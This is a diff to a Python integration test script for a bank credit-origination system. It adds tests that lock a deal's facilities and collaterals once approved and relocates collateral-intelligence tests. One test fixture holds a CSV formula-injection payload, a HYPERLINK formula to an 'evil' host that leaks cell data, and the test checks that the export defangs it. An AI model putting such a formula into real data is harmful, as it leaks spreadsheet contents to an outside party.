@@ -286,6 +286,55 @@ st, pricing = call("POST", f"/risk/api/risk/{ref}/pricing", actor="rm.user")
 check("pricing produced", st == 200, f"{st} {pricing}")
 check("recommended rate above cost of funds", pricing["recommendedRate"] > 0.075, str(pricing.get("recommendedRate")))
 
+# STRUCTURE BEFORE ROUTING. The facility / collateral / sublimit structure is built while the deal is
+# still structuring — capital and pricing above are computed before it, exactly as they always were —
+# and it is what the DoA matrix routes on (the deal total, §8). It used to be added in §16, AFTER the
+# committee's CONDITIONAL_APPROVE: the very hole that let a sanction bind less than what got booked.
+# Once a credit decision is routed or decided the structure is LOCKED, which §16 now asserts.
+print("== 7b. Facilities · collaterals · envelope (built BEFORE routing) ==")
+st, fac = call("POST", f"/origination/api/applications/{ref}/facilities",
+               {"facilityType": "WORKING_CAPITAL", "amount": 150_000_000, "currency": "INR",
+                "tenorMonths": 12, "purpose": "Working capital line", "indicativeRate": 0.105}, actor="rm.user")
+check("additional facility added", st == 200 and not fac["primary"], f"{st}")
+st, facs = call("GET", f"/origination/api/applications/{ref}/facilities")
+check("primary + additional facility listed", st == 200 and len(facs) >= 2, f"{st} {len(facs) if facs else 0}")
+st, col = call("POST", f"/origination/api/applications/{ref}/collaterals",
+               {"collateralType": "RECEIVABLES", "description": "Trade receivables pool",
+                "marketValue": 200_000_000, "haircut": 0.5, "perfectionStatus": "IN_PROGRESS"}, actor="analyst.user")
+check("additional collateral added", st == 200, f"{st}")
+st, env = call("GET", f"/origination/api/applications/{ref}/envelope")
+check("deal envelope returns multi-facility/multi-collateral", st == 200 and len(env["facilities"]) >= 2 and len(env["collaterals"]) >= 2, f"{st}")
+
+print("== 7c. Sublimits and interchangeability ==")
+# Use the WC facility we added to build a CC/LC/BG sublimit set, with CC+LC interchangeable.
+wc = next((f for f in facs if f["facilityType"] == "WORKING_CAPITAL"), facs[-1])
+def add_sublimit(code, ptype, amount, group=None):
+    return call("POST", f"/origination/api/applications/facilities/{wc['id']}/sublimits",
+                {"code": code, "productType": ptype, "amount": amount, "currency": wc["currency"],
+                 "tenorMonths": 12, "purpose": code, "interchangeableGroup": group}, actor="analyst.user")
+st, s1 = add_sublimit("CC", "CASH_CREDIT", 60_000_000, "WC_FUNDED")
+st2, s2 = add_sublimit("BD", "BILL_DISCOUNTING", 40_000_000, "WC_FUNDED")
+st3, s3 = add_sublimit("BG", "BANK_GUARANTEE", 50_000_000, None)   # hard cap, not fungible
+check("CC + BD + BG sublimits added under WC", st == 200 and st2 == 200 and st3 == 200, f"{st}/{st2}/{st3}")
+# Negative: a sublimit that would overflow the facility cap must be rejected.
+st_over, _ = add_sublimit("EXTRA", "OVERDRAFT", 999_000_000, None)
+check("sublimit exceeding facility cap rejected (400)", st_over == 400, f"{st_over}")
+# Verify enriched facility view exposes sublimits + the WC_FUNDED interchangeability pool.
+st, fv = call("GET", f"/origination/api/applications/{ref}/facilities/view")
+check("facility view returned", st == 200, f"{st}")
+wc_view = next((f for f in fv if f["id"] == wc["id"]), {})
+check("WC facility view has 3 sublimits", len(wc_view.get("sublimits", [])) == 3,
+      str(len(wc_view.get("sublimits", []))))
+# Interchangeable-group combined cap is the SHARED cap (max member amount), NOT the sum of members
+# (members of a fungible pool share one cap; summing double-counts the same headroom). CC 60m + BD 40m
+# => shared cap 60m. (Runtime pooled-headroom enforcement in limit-service is unchanged.)
+check("WC_FUNDED group has 2 members and shared cap 60m (max member, not the 100m sum)",
+      any(g["groupKey"] == "WC_FUNDED" and g["memberCount"] == 2 and abs(g["combinedCap"] - 60_000_000) < 1
+          for g in wc_view.get("interchangeabilityGroups", [])),
+      str(wc_view.get("interchangeabilityGroups")))
+check("BG sublimit is non-fungible (hard cap)",
+      any(s["code"] == "BG" and not s["fungible"] for s in wc_view.get("sublimits", [])))
+
 print("== 8. Approval workflow (DoA) ==")
 st, cov = call("POST", f"/decision/api/decisions/{ref}/covenants", {
     "covenantType": "FINANCIAL_MAINTENANCE", "metric": "DSCR", "operator": ">=", "threshold": 1.25,
@@ -319,10 +368,12 @@ check("required authority resolved", required in ("RM_HEAD", "CREDIT_OFFICER", "
 check("routed decision names its Stage-4 committee tier", bool(dec.get("committeeLabel")), dec.get("committeeLabel"))
 check("routed decision carries committee composition", bool(dec.get("committeeComposition")), dec.get("committeeComposition"))
 # Routing evidence (V99.1): the basis, the pack and the rule the matrix was evaluated under.
-check("a single-facility deal routes on its requested amount (REQUESTED_AMOUNT_SINGLE_FACILITY)",
-      dec.get("routedExposure") == dec.get("amount") == 800_000_000
-      and (dec.get("routingBasis") or {}).get("basis") == "REQUESTED_AMOUNT_SINGLE_FACILITY",
+# The structure built in §7b (800M term loan + 150M working capital) is what gets routed: the deal TOTAL.
+check("a two-facility deal routes on its DEAL TOTAL (800M + 150M = 950M, SUM_OF_MAIN_LINE_FACILITIES)",
+      dec.get("amount") == 800_000_000 and dec.get("routedExposure") == 950_000_000
+      and (dec.get("routingBasis") or {}).get("basis") == "SUM_OF_MAIN_LINE_FACILITIES",
       str((dec.get("routedExposure"), dec.get("amount"), (dec.get("routingBasis") or {}).get("basis"))))
+ROUTED_EXPOSURE = dec.get("routedExposure")
 check("the routing evidence names the DOA_MATRIX pack + version and the rule applied",
       bool(dec.get("doaPackCode")) and isinstance(dec.get("doaPackVersion"), int) and bool(dec.get("ruleApplied")),
       str((dec.get("doaPackCode"), dec.get("doaPackVersion"), dec.get("ruleApplied"))))
@@ -330,10 +381,10 @@ check("the rule text quotes no sentinel ceiling (no number longer than 20 digits
       _longest_number(dec.get("ruleApplied")) <= 20, str(dec.get("ruleApplied")))
 
 # ---- DIRECTION 1: a committee-class authority is decided by a COMMITTEE (P0-3a) ----
-# 800M is above the CREDIT_OFFICER band, so this routes CREDIT_COMMITTEE or (escalated) BOARD_COMMITTEE.
+# 950M is above the CREDIT_OFFICER band, so this routes CREDIT_COMMITTEE or (escalated) BOARD_COMMITTEE.
 # Neither seeded level declares `committee`, yet both are committee authorities: the invariant forces
 # committee mode with a quorum of at least two distinct members, the router excluded.
-check("an 800M deal routes to a committee-class authority", required in ("CREDIT_COMMITTEE", "BOARD_COMMITTEE"),
+check("a 950M deal routes to a committee-class authority", required in ("CREDIT_COMMITTEE", "BOARD_COMMITTEE"),
       required)
 check("committee-class authority => committee mode, quorum >= 2, decisionMode COMMITTEE",
       dec.get("committeeMode") is True and dec.get("quorumRequired", 0) >= 2
@@ -401,6 +452,11 @@ call("POST", f"/risk/api/risk/{sref}/rating/confirm", actor="credit.officer")
 st, sdec = call("POST", f"/decision/api/decisions/{sref}/route", actor="credit.ops")
 check("a 40M deal routes to an INDIVIDUAL tier (RM_HEAD / CREDIT_OFFICER)",
       st == 200 and sdec.get("requiredAuthority") in ("RM_HEAD", "CREDIT_OFFICER"), f"{st} {sdec}")
+# (The main deal now routes on its two-facility total, so the single-facility basis is pinned here.)
+check("a single-facility deal routes on its requested amount (REQUESTED_AMOUNT_SINGLE_FACILITY)",
+      sdec.get("routedExposure") == sdec.get("amount") == 40_000_000
+      and (sdec.get("routingBasis") or {}).get("basis") == "REQUESTED_AMOUNT_SINGLE_FACILITY",
+      str((sdec.get("routedExposure"), sdec.get("amount"), (sdec.get("routingBasis") or {}).get("basis"))))
 check("an individual tier stays single-signatory: committeeMode false, quorum 1, no gate",
       sdec.get("committeeMode") is False and sdec.get("quorumRequired") == 1
       and sdec.get("decisionMode") == "SINGLE_SIGNATORY" and sdec.get("approvalGateStageKey") is None,
@@ -459,49 +515,33 @@ check("core-banking re-ingest idempotent", st == 200 and r2["duplicate"], f"{st}
 st, ecl2 = call("GET", f"/portfolio/api/portfolio/exposures/{ref}/ecl/latest")
 check("ECL latest readable (GET)", st == 200 and ecl2["stage"].startswith("STAGE"), f"{st}")
 
-print("== 16. Facilities · collaterals · envelope ==")
-st, fac = call("POST", f"/origination/api/applications/{ref}/facilities",
-               {"facilityType": "WORKING_CAPITAL", "amount": 150_000_000, "currency": "INR",
-                "tenorMonths": 12, "purpose": "Working capital line", "indicativeRate": 0.105}, actor="rm.user")
-check("additional facility added", st == 200 and not fac["primary"], f"{st}")
-st, facs = call("GET", f"/origination/api/applications/{ref}/facilities")
-check("primary + additional facility listed", st == 200 and len(facs) >= 2, f"{st} {len(facs) if facs else 0}")
-st, col = call("POST", f"/origination/api/applications/{ref}/collaterals",
-               {"collateralType": "RECEIVABLES", "description": "Trade receivables pool",
-                "marketValue": 200_000_000, "haircut": 0.5, "perfectionStatus": "IN_PROGRESS"}, actor="analyst.user")
-check("additional collateral added", st == 200, f"{st}")
-st, env = call("GET", f"/origination/api/applications/{ref}/envelope")
-check("deal envelope returns multi-facility/multi-collateral", st == 200 and len(env["facilities"]) >= 2 and len(env["collaterals"]) >= 2, f"{st}")
-
-print("== 16b. Sublimits and interchangeability ==")
-# Use the WC facility we added to build a CC/LC/BG sublimit set, with CC+LC interchangeable.
-wc = next((f for f in facs if f["facilityType"] == "WORKING_CAPITAL"), facs[-1])
-def add_sublimit(code, ptype, amount, group=None):
-    return call("POST", f"/origination/api/applications/facilities/{wc['id']}/sublimits",
-                {"code": code, "productType": ptype, "amount": amount, "currency": wc["currency"],
-                 "tenorMonths": 12, "purpose": code, "interchangeableGroup": group}, actor="analyst.user")
-st, s1 = add_sublimit("CC", "CASH_CREDIT", 60_000_000, "WC_FUNDED")
-st2, s2 = add_sublimit("BD", "BILL_DISCOUNTING", 40_000_000, "WC_FUNDED")
-st3, s3 = add_sublimit("BG", "BANK_GUARANTEE", 50_000_000, None)   # hard cap, not fungible
-check("CC + BD + BG sublimits added under WC", st == 200 and st2 == 200 and st3 == 200, f"{st}/{st2}/{st3}")
-# Negative: a sublimit that would overflow the facility cap must be rejected.
-st_over, _ = add_sublimit("EXTRA", "OVERDRAFT", 999_000_000, None)
-check("sublimit exceeding facility cap rejected (400)", st_over == 400, f"{st_over}")
-# Verify enriched facility view exposes sublimits + the WC_FUNDED interchangeability pool.
-st, fv = call("GET", f"/origination/api/applications/{ref}/facilities/view")
-check("facility view returned", st == 200, f"{st}")
-wc_view = next((f for f in fv if f["id"] == wc["id"]), {})
-check("WC facility view has 3 sublimits", len(wc_view.get("sublimits", [])) == 3,
-      str(len(wc_view.get("sublimits", []))))
-# Interchangeable-group combined cap is the SHARED cap (max member amount), NOT the sum of members
-# (members of a fungible pool share one cap; summing double-counts the same headroom). CC 60m + BD 40m
-# => shared cap 60m. (Runtime pooled-headroom enforcement in limit-service is unchanged.)
-check("WC_FUNDED group has 2 members and shared cap 60m (max member, not the 100m sum)",
-      any(g["groupKey"] == "WC_FUNDED" and g["memberCount"] == 2 and abs(g["combinedCap"] - 60_000_000) < 1
-          for g in wc_view.get("interchangeabilityGroups", [])),
-      str(wc_view.get("interchangeabilityGroups")))
-check("BG sublimit is non-fungible (hard cap)",
-      any(s["code"] == "BG" and not s["fungible"] for s in wc_view.get("sublimits", [])))
+print("== 16. Structure of record is LOCKED by the credit decision ==")
+# The committee DECIDED the deal on the structure built in §7b (and §9 moved its status to APPROVED).
+# Every structure write is now refused 409 — the ADD paths too, which used to have no gate at all (a
+# facility or a collateral could be added to a decided deal, and a sublimit add was "permissive at any
+# status") — and the envelope, whose total IS the routed exposure, stays byte-identical.
+st, env_locked = call("GET", f"/origination/api/applications/{ref}/envelope")
+check("non-vacuity: the decided envelope's total is the decision's routed exposure (950M)",
+      st == 200 and abs(env_locked.get("totalProposedAmount", 0) - 950_000_000) < 1
+      and abs(env_locked.get("totalProposedAmount", 0) - (ROUTED_EXPOSURE or 0)) < 1,
+      f"{st} total={(env_locked or {}).get('totalProposedAmount')} routed={ROUTED_EXPOSURE}")
+st, r = call("POST", f"/origination/api/applications/{ref}/facilities",
+             {"facilityType": "WORKING_CAPITAL", "amount": 900_000_000, "currency": "INR",
+              "tenorMonths": 12, "purpose": "added after the decision", "indicativeRate": 0.105}, actor="rm.user")
+check("adding a facility to the DECIDED deal is refused (409)", st == 409, f"{st} {r}")
+st, r = call("PATCH", f"/origination/api/applications/facilities/{wc['id']}", {"amount": 800_000_000},
+             actor="rm.user")
+check("raising a facility amount on the DECIDED deal is refused (409)", st == 409, f"{st} {r}")
+st, r = call("POST", f"/origination/api/applications/{ref}/collaterals",
+             {"collateralType": "RECEIVABLES", "description": "added after the decision",
+              "marketValue": 50_000_000, "haircut": 0.5, "perfectionStatus": "IN_PROGRESS"}, actor="analyst.user")
+check("adding a collateral to the DECIDED deal is refused (409)", st == 409, f"{st} {r}")
+st, r = add_sublimit("LATE", "OVERDRAFT", 10_000_000, None)
+check("adding a sublimit to the DECIDED deal is refused (409)", st == 409, f"{st} {r}")
+st, env_after_lock = call("GET", f"/origination/api/applications/{ref}/envelope")
+check("INVARIANT: the decided envelope is byte-identical after the refused structure writes",
+      st == 200 and json.dumps(env_after_lock, sort_keys=True) == json.dumps(env_locked, sort_keys=True),
+      f"{(env_locked or {}).get('totalProposedAmount')} -> {(env_after_lock or {}).get('totalProposedAmount')}")
 
 print("== 17. Covenant testing history ==")
 st, tests = call("POST", f"/decision/api/decisions/{ref}/covenants/test", actor="analyst.user")
@@ -2020,8 +2060,48 @@ check("SEMI_ANNUAL MER renewal rolls forward by 6 months (2026-12-01), not +1 ye
       f"{st} status={sa_ver.get('status')} due={sa_ver.get('dueDate')}")
 
 print("== 45. Collateral intelligence: type-aware extraction · LTV revaluation · charge-Excel ==")
+# 45 (locked deal). The main deal is DECIDED, so its collateral of record is LOCKED (§16): the confirm that would
+# MATERIALISE a collateral onto it is refused 409 and leaves the extraction SUGGESTED. (It used to
+# create a real Collateral on the decided deal.) The collateral-intelligence lifecycle below therefore
+# runs on a STRUCTURING deal of the same obligor — spread, rated and confirmed, never routed — so its
+# authoritative-rating invariant still has a subject.
+st, locked_cols0 = call("GET", f"/origination/api/applications/{ref}/collaterals")
+st, locked_ex = call("POST", f"/origination/api/collateral-intel/{ref}/extract",
+                     {"documentKind": "VALUATION_REPORT",
+                      "text": "VALUATION REPORT\nProperty type: Warehouse\nMarket value: INR 4,80,00,000\n"
+                              "Valuation date: 2026-03-15\nValuer: Knight & Co Surveyors\n"}, actor="analyst.user")
+check("an extraction on the DECIDED deal is still produced (advisory, SUGGESTED)",
+      st == 200 and (locked_ex or {}).get("status") == "SUGGESTED", f"{st}")
+st, r = call("POST", f"/origination/api/collateral-intel/extractions/{(locked_ex or {}).get('id')}/confirm",
+             {"marketValue": 48000000, "perfectionStatus": "PERFECTED"}, actor="analyst.user")
+check("...but confirming it onto the DECIDED deal is refused (409) — no collateral of record is created",
+      st == 409, f"{st} {r}")
+st, locked_exs = call("GET", f"/origination/api/collateral-intel/{ref}/extractions")
+_still = next((x for x in (locked_exs or []) if x.get("id") == (locked_ex or {}).get("id")), {})
+st2, locked_cols1 = call("GET", f"/origination/api/applications/{ref}/collaterals")
+check("INVARIANT: the refused confirm left the extraction SUGGESTED and the decided deal's collaterals unchanged",
+      _still.get("status") == "SUGGESTED" and _still.get("linkedCollateralId") is None
+      and json.dumps(locked_cols1, sort_keys=True) == json.dumps(locked_cols0, sort_keys=True),
+      f"{_still.get('status')} {len(locked_cols0 or [])} -> {len(locked_cols1 or [])}")
+
+st, _col_app = call("POST", "/origination/api/applications", {
+    "counterpartyId": cp_id, "counterpartyRef": cp["reference"], "counterpartyName": cp["legalName"],
+    "jurisdiction": "IN-RBI", "segment": "MID_CORPORATE", "facilityType": "TERM_LOAN",
+    "requestedAmount": 100_000_000, "currency": "INR", "tenorMonths": 36, "purpose": "Collateral intelligence",
+    "collateralType": "PROPERTY", "collateralValue": 150_000_000, "secured": True}, actor="rm.user")
+check("structuring deal for the collateral-intelligence lifecycle created", st == 200, f"{st} {_col_app}")
+col_ref = _col_app["reference"]
+call("POST", f"/origination/api/applications/{col_ref}/spread", {"periods": [
+    period("FY2024", "IND_AS", 5e9, 3.2e9, 0.9e9, 0.2e9, 0.15e9, 0.12e9, 6e9, 2.5e9, 0.6e9, 1.5e9, 0.5e9, 1.2e9, 0.2e9, 2.8e9, 0.7e9),
+    period("FY2023", "IND_AS", 4.5e9, 2.95e9, 0.85e9, 0.18e9, 0.16e9, 0.10e9, 5.6e9, 2.3e9, 0.5e9, 1.45e9, 0.55e9, 1.25e9, 0.2e9, 2.5e9, 0.6e9)]},
+    actor="analyst.user")
+call("POST", f"/origination/api/applications/{col_ref}/spread/confirm", actor="credit.officer")
+call("POST", f"/risk/api/risk/{col_ref}/rate", actor="analyst.user")
+st, _col_rating = call("POST", f"/risk/api/risk/{col_ref}/rating/confirm", actor="credit.officer")
+check("...spread, rated and its rating confirmed (never routed: the structure stays open)",
+      st == 200 and (_col_rating or {}).get("confirmed") is True, f"{st}")
 # 45a. Snapshot the authoritative rating for the unchanged-by-collateral invariant
-st, pre_col = call("GET", f"/risk/api/risk/{ref}")
+st, pre_col = call("GET", f"/risk/api/risk/{col_ref}")
 pre_col_grade = pre_col["rating"]["finalGrade"]
 
 # 45b. Extract from a property valuation report
@@ -2035,7 +2115,7 @@ val_text = (
     "Valuer: Knight & Co Surveyors\n"
     "Area: 28000 sqft\n"
 )
-st, col_ex = call("POST", f"/origination/api/collateral-intel/{ref}/extract",
+st, col_ex = call("POST", f"/origination/api/collateral-intel/{col_ref}/extract",
                   {"documentKind": "VALUATION_REPORT", "text": val_text}, actor="analyst.user")
 check("valuation extraction returns SUGGESTED candidate",
       st == 200 and col_ex["status"] == "SUGGESTED" and col_ex["advisory"] is True, f"{st}")
@@ -2078,14 +2158,14 @@ ins_text = (
     "Premium: AED 175,000\n"
     "Valid until: 2027-03-14\n"
 )
-st, ins_ex = call("POST", f"/origination/api/collateral-intel/{ref}/extract",
+st, ins_ex = call("POST", f"/origination/api/collateral-intel/{col_ref}/extract",
                   {"documentKind": "INSURANCE_POLICY", "text": ins_text}, actor="analyst.user")
 check("insurance extraction parsed policy + insurer + sumInsured + validUntil",
       st == 200 and all(k in ins_ex["fields"] for k in ("policyNo", "insurerName", "sumInsured", "validUntil"))
       and not ins_ex["missingMandatory"],
       f"missing={ins_ex.get('missingMandatory')} fields={list(ins_ex['fields'].keys())}")
 
-st, veh_ex = call("POST", f"/origination/api/collateral-intel/{ref}/extract",
+st, veh_ex = call("POST", f"/origination/api/collateral-intel/{col_ref}/extract",
                   {"documentKind": "VEHICLE_RC", "text": "Vehicle: Tata 5252.S\nMake: Tata\nModel: 5252.S"},
                   actor="analyst.user")
 check("vehicle extraction surfaces missing mandatory fields",
@@ -2095,7 +2175,7 @@ st, veh_rej = call("POST", f"/origination/api/collateral-intel/extractions/{veh_
 check("reject path -> REJECTED", st == 200 and veh_rej["status"] == "REJECTED", f"{st}")
 
 # 45e. Snapshot live collateral MV before revaluation (for the apply-step assertion)
-st, cols_before = call("GET", f"/origination/api/applications/{ref}/collaterals")
+st, cols_before = call("GET", f"/origination/api/applications/{col_ref}/collaterals")
 target = next((c for c in cols_before if c["id"] == collateral_id), None)
 check("live collateral on file pre-revaluation",
       target is not None and abs(target["marketValue"] - 48000000) < 1, str(target))
@@ -2110,12 +2190,12 @@ check("revaluation produced LTV breach (drawn 24m / new 20m = 1.20 > 0.80)",
       and abs(reval["ltvAfter"] - 1.20) < 1e-6 and reval["confirmStatus"] == "PENDING", f"{st} {reval}")
 check("revaluation stamped as AI advisory event (audit + flag)",
       reval["triggeredBy"] == "risk.officer", f"triggeredBy={reval.get('triggeredBy')}")
-st, reval_aud = call("GET", f"/origination/api/audit/subject?type=Application&id={ref}")
+st, reval_aud = call("GET", f"/origination/api/audit/subject?type=Application&id={col_ref}")
 check("COLLATERAL_REVALUED stamped on the application audit trail",
       any(e.get("eventType") == "COLLATERAL_REVALUED" for e in (reval_aud or [])), "")
 
 # 45g. INVARIANT — pending revaluation does NOT mutate live collateral MV
-st, cols_mid = call("GET", f"/origination/api/applications/{ref}/collaterals")
+st, cols_mid = call("GET", f"/origination/api/applications/{col_ref}/collaterals")
 mid_target = next((c for c in cols_mid if c["id"] == collateral_id), None)
 check("live collateral MV UNCHANGED by pending revaluation",
       mid_target is not None and abs(mid_target["marketValue"] - 48000000) < 1,
@@ -2129,7 +2209,7 @@ check("revaluation APPLIED on human confirm",
 st, re_apply = call("POST", f"/origination/api/collateral-intel/revaluations/{reval['id']}/review",
                     {"apply": True}, actor="analyst.user")
 check("re-review rejected (already APPLIED, 409)", st == 409, f"{st}")
-st, cols_after = call("GET", f"/origination/api/applications/{ref}/collaterals")
+st, cols_after = call("GET", f"/origination/api/applications/{col_ref}/collaterals")
 after_target = next((c for c in cols_after if c["id"] == collateral_id), None)
 check("live collateral MV updated only AFTER human apply",
       after_target is not None and abs(after_target["marketValue"] - 20000000) < 1,
@@ -2141,13 +2221,13 @@ st, reval2 = call("POST", f"/origination/api/collateral-intel/collaterals/{colla
                    "trigger": "PERIODIC", "ltvThreshold": 0.80}, actor="risk.officer")
 check("benign revaluation flagged INFO (LTV 0.40 < 0.80)",
       st == 200 and reval2["ltvBreached"] is False and reval2["alertSeverity"] == "INFO", f"{st} {reval2}")
-st, revals = call("GET", f"/origination/api/collateral-intel/{ref}/revaluations")
+st, revals = call("GET", f"/origination/api/collateral-intel/{col_ref}/revaluations")
 check("revaluations listed in descending order", st == 200 and len(revals) >= 2 and revals[0]["id"] > revals[1]["id"], f"{st}")
 
 # 45j. Charge-Excel — CSV (Excel-compatible)
 import urllib.request
 gw = "http://localhost:8080"
-req_csv = urllib.request.Request(f"{gw}/origination/api/collateral-intel/{ref}/charge-excel",
+req_csv = urllib.request.Request(f"{gw}/origination/api/collateral-intel/{col_ref}/charge-excel",
                                  headers={"X-Actor": "credit.ops"})
 with urllib.request.urlopen(req_csv, timeout=30) as r:
     csv_status = r.status
@@ -2165,13 +2245,13 @@ check("charge-Excel header + per-collateral rows",
 
 # 45j.1 CSV / formula-injection defang — register collateral whose description starts
 # with a formula trigger and verify the export prefixes it with a single apostrophe.
-st, evil_col = call("POST", f"/origination/api/applications/{ref}/collaterals",
+st, evil_col = call("POST", f"/origination/api/applications/{col_ref}/collaterals",
                     {"collateralType": "PROPERTY",
                      "description": "=HYPERLINK(\"http://evil/?leak=A1\",\"click\")",
                      "marketValue": 1000000.0, "haircut": 0.5,
                      "perfectionStatus": "IN_PROGRESS"}, actor="analyst.user")
 check("collateral with formula-trigger description created (test fixture)", st == 200, f"{st}")
-req_csv2 = urllib.request.Request(f"{gw}/origination/api/collateral-intel/{ref}/charge-excel",
+req_csv2 = urllib.request.Request(f"{gw}/origination/api/collateral-intel/{col_ref}/charge-excel",
                                   headers={"X-Actor": "credit.ops"})
 with urllib.request.urlopen(req_csv2, timeout=30) as r:
     csv2_body = r.read().decode()
@@ -2194,7 +2274,7 @@ st, bad_date = call("POST", f"/origination/api/collateral-intel/collaterals/{col
 check("invalid effectiveDate rejected (400, not 500)", st == 400, f"{st}")
 
 # 45k. INVARIANT — authoritative rating untouched by collateral intelligence
-st, post_col = call("GET", f"/risk/api/risk/{ref}")
+st, post_col = call("GET", f"/risk/api/risk/{col_ref}")
 check("AUTHORITATIVE rating UNCHANGED by collateral extraction + revaluation",
       post_col["rating"]["finalGrade"] == pre_col_grade,
       f"{pre_col_grade} -> {post_col['rating']['finalGrade']}")
